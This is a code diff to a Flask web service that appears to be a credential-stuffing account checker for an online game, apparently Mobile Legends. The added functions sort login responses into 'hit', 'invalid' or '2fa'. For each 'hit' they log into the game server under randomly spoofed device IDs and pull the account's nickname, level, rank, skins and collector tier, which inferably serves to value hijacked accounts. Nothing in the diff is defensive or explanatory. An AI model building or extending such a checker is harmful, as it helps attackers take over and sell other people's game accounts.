@@ -1656,6 +1656,298 @@ def _try_login_once(account, password, kill_gen_snapshot, proxy_pw=None, proxy_c
     _record_timeout()
     return ('retry', 'captcha_timeout', None)
 
+
+def _parse_json_maybe(payload):
+    if isinstance(payload, dict):
+        return payload
+    if isinstance(payload, (bytes, bytearray)):
+        try:
+            payload = payload.decode('utf-8', errors='ignore')
+        except Exception:
+            return {}
+    if isinstance(payload, str):
+        s = payload.strip()
+        if not s:
+            return {}
+        try:
+            return json.loads(s)
+        except Exception:
+            # sometimes double-wrapped
+            try:
+                return json.loads(s[s.find('{'):s.rfind('}') + 1])
+            except Exception:
+                return {'_raw': s[:2000]}
+    return {}
+
+
+def _login_classify_body(body):
+    """Return hit | invalid | 2fa | error from ML login JSON body."""
+    if not isinstance(body, dict):
+        return 'error'
+    raw = (json.dumps(body, ensure_ascii=False) + ' ' + str(body.get('message') or '')).lower()
+    code = body.get('code')
+    try:
+        code_i = int(code) if code is not None and str(code).strip() != '' else None
+    except Exception:
+        code_i = None
+    if (
+        code_i == 1005
+        or 'passwderror' in raw
+        or 'error_passwderror' in raw
+        or 'wrong password' in raw
+        or 'password error' in raw
+    ):
+        return 'invalid'
+    if (
+        'needemailcode' in raw
+        or 'error_needemailcode' in raw
+        or 'email code' in raw
+        or '2fa' in raw
+        or code_i in (1006, 1007, 1010)
+    ):
+        return '2fa'
+    if code_i == 0 or code == '0' or body.get('success') is True:
+        return 'hit'
+    # some builds only set message success
+    if 'success' in raw and 'error' not in raw and code_i in (0, None):
+        return 'hit'
+    if code_i is not None and code_i != 0:
+        return 'error'
+    return 'error'
+
+
+def _dig_role_zone(obj, depth=0):
+    """Best-effort extract role_id + zone from nested login body."""
+    if depth > 6 or obj is None:
+        return None, None
+    if isinstance(obj, dict):
+        keys = {str(k).lower(): k for k in obj.keys()}
+        role = None
+        zone = None
+        for rk in ('role_id', 'roleid', 'playerid', 'player_id', 'account_id', 'uid', 'guid'):
+            if rk in keys:
+                try:
+                    role = int(obj[keys[rk]])
+                except Exception:
+                    role = obj[keys[rk]]
+                break
+        for zk in ('zone_id', 'zoneid', 'zone', 'server_id', 'serverid', 'server'):
+            if zk in keys:
+                try:
+                    zone = int(obj[keys[zk]])
+                except Exception:
+                    zone = obj[keys[zk]]
+                break
+        if role is not None and zone is not None:
+            try:
+                return int(role), int(zone)
+            except Exception:
+                pass
+        for v in obj.values():
+            r, z = _dig_role_zone(v, depth + 1)
+            if r is not None and z is not None:
+                return r, z
+    elif isinstance(obj, list):
+        for v in obj[:20]:
+            r, z = _dig_role_zone(v, depth + 1)
+            if r is not None and z is not None:
+                return r, z
+    return None, None
+
+
+def _simple_info_from_lookup_info(info):
+    """Strip heavy fields — only what website collector UI needs."""
+    if not info or not isinstance(info, dict):
+        return None
+    pts = info.get('collector_point')
+    if pts is None:
+        pts = info.get('collector_points')
+    try:
+        pts = int(pts) if pts is not None else None
+    except Exception:
+        pts = None
+    tier = info.get('collector_tier') or info.get('collector')
+    # normalize Galaxy extension for high points
+    if pts is not None:
+        if pts < 1000:
+            tier = 'New Collector'
+        elif pts >= 500000:
+            tier = 'Galaxy Collector'
+        elif not tier or str(tier).lower() in ('no tier', 'unknown', 'n/a'):
+            try:
+                Lookup = _load_lookup()
+                if Lookup and hasattr(Lookup, 'map_collector_point'):
+                    tier = Lookup.map_collector_point(pts)
+            except Exception:
+                pass
+    nick = info.get('nickname') or info.get('name')
+    level = info.get('level')
+    rank = info.get('current_rank') or info.get('rank') or info.get('high_rank')
+    skins = info.get('skin_count')
+    heroes = info.get('hero_count')
+    return {
+        'nickname': nick if nick is not None else '—',
+        'level': level if level is not None else '—',
+        'rank': rank if rank is not None else '—',
+        'current_rank': rank if rank is not None else '—',
+        'skin_count': skins if skins is not None else '—',
+        'hero_count': heroes if heroes is not None else '—',
+        'collector_point': pts,
+        'collector_tier': tier or 'New Collector',
+    }
+
+
+def _fetch_simple_profile(role_id, zone_id, max_tries=2):
+    """Game-protocol profile for a role after email login is valid."""
+    Lookup = _load_lookup()
+    if Lookup is None:
+        return None
+    try:
+        role_i = int(role_id)
+        zone_i = int(zone_id)
+    except Exception:
+        return None
+    models = list(getattr(Lookup, 'DEVICE_MODELS', []) or [])
+    candidates = []
+    try:
+        if hasattr(Lookup, 'load_device_ids'):
+            candidates = list(Lookup.load_device_ids() or [])
+    except Exception:
+        candidates = []
+    if not candidates:
+        candidates = list(getattr(Lookup, 'DEVICE_IDS', []) or [])
+    if not candidates:
+        return None
+    import random as _rnd
+    for attempt in range(max_tries):
+        conn = None
+        try:
+            device_id = _rnd.choice(candidates)
+            model = _rnd.choice(models) if models else None
+            conn = Lookup.GameConnection(device_id=device_id, device_model=model)
+            if not conn.login_to_login_server():
+                continue
+            if not conn.get_game_server():
+                continue
+            if not conn.connect_to_game_server():
+                continue
+            info = None
+            try:
+                role = conn.get_role_info(role_i, zone_i)
+                if role is not None:
+                    try:
+                        info = Lookup.extract_player_data(
+                            {0: [{0: role_i, 1: zone_i, 2: ''}]}, role
+                        )
+                    except Exception:
+                        info = None
+            except Exception as e:
+                print(f"  [info] get_role_info {e}", flush=True)
+            if not info:
+                try:
+                    result = conn.lookup_player(str(role_i), search_type='id', server_filter=zone_i)
+                    if result:
+                        info = Lookup.extract_player_data(result)
+                except Exception as e:
+                    print(f"  [info] lookup_player {e}", flush=True)
+            try:
+                conn.cleanup()
+            except Exception:
+                pass
+            simple = _simple_info_from_lookup_info(info)
+            if simple:
+                print(
+                    f"  [info] OK role={role_i}/{zone_i} "
+                    f"{simple.get('nickname')} lv{simple.get('level')} "
+                    f"{simple.get('collector_tier')}",
+                    flush=True,
+                )
+                return simple
+        except Exception as e:
+            print(f"  [info] try{attempt+1} {e}", flush=True)
+            try:
+                if conn:
+                    conn.cleanup()
+            except Exception:
+                pass
+    return None
+
+
+def _enrich_login_payload(payload, status_code=None, attempts_used=None):
+    """
+    Turn raw login body into website-friendly result.
+    On hit: attach simple profile (nickname/level/rank/skins/collector) when possible.
+    """
+    body = {}
+    base = {}
+    if isinstance(payload, dict) and ('body' in payload or 'ok' in payload):
+        base = dict(payload)
+        body = _parse_json_maybe(payload.get('body', payload))
+    else:
+        body = _parse_json_maybe(payload)
+        base = {}
+
+    status = _login_classify_body(body) if body else 'error'
+    if not body and isinstance(payload, dict) and payload.get('ok') is False:
+        status = 'error'
+
+    out = {
+        'ok': True if status in ('hit', 'invalid', '2fa') else bool(base.get('ok', False)),
+        'status': status,
+        'hit': status == 'hit',
+        'body': body if body else (payload if isinstance(payload, (dict, str)) else str(payload)[:2000]),
+        'status_code': status_code if status_code is not None else base.get('status_code'),
+    }
+    if attempts_used is not None:
+        out['attempts_used'] = attempts_used
+    if status == 'invalid':
+        out['error'] = 'invalid'
+        out['reason'] = str(body.get('message') or 'Error_PasswdError')
+        try:
+            record_login_verdict('invalid')
+        except Exception:
+            pass
+        return out
+    if status == '2fa':
+        out['error'] = '2fa'
+        out['reason'] = str(body.get('message') or 'Error_NeedEmailCode_login')
+        try:
+            record_login_verdict('error')
+        except Exception:
+            pass
+        return out
+    if status != 'hit':
+        out['ok'] = False
+        out['error'] = base.get('error') or 'login_error'
+        out['reason'] = str(body.get('message') or base.get('detail') or status)
+        try:
+            record_login_verdict('error')
+        except Exception:
+            pass
+        return out
+
+    # HIT — try profile enrich
+    try:
+        record_login_verdict('valid')
+    except Exception:
+        pass
+    role_id, zone_id = _dig_role_zone(body)
+    info = None
+    if role_id is not None and zone_id is not None:
+        print(f"  [info] fetch profile role={role_id} zone={zone_id}", flush=True)
+        info = _fetch_simple_profile(role_id, zone_id)
+    else:
+        print("  [info] hit but no role/zone in login body — skip profile", flush=True)
+
+    if info:
+        out.update(info)
+        out['player'] = info
+        out['reason'] = 'Valid account (hit) + info'
+    else:
+        out['reason'] = 'Valid account (hit)'
+    return out
+
+
 @app.route('/api/login', methods=['POST'])
 def api_login():
     d = request.get_json(force=True, silent=True) or {}
@@ -1685,11 +1977,12 @@ def api_login():
         kind, payload, status_code = _try_login_once(account, password, kill_snap, proxy_pw=proxy_pw, proxy_curl=proxy_curl)
         if kind == 'json':
             _record_alive()
-            return jsonify({'ok': True, 'status_code': status_code, 'body': payload, 'attempts_used': attempt})
+            enriched = _enrich_login_payload(payload, status_code=status_code, attempts_used=attempt)
+            return jsonify(enriched)
         if kind == 'done':
             _record_alive()
-            payload['attempts_used'] = attempt
-            return jsonify(payload)
+            enriched = _enrich_login_payload(payload, attempts_used=attempt)
+            return jsonify(enriched)
         last_reason = payload
         print(f"  \033[93m* attempt {attempt} failed: {payload}\033[0m", flush=True)
         if payload == 'killed_by_user':
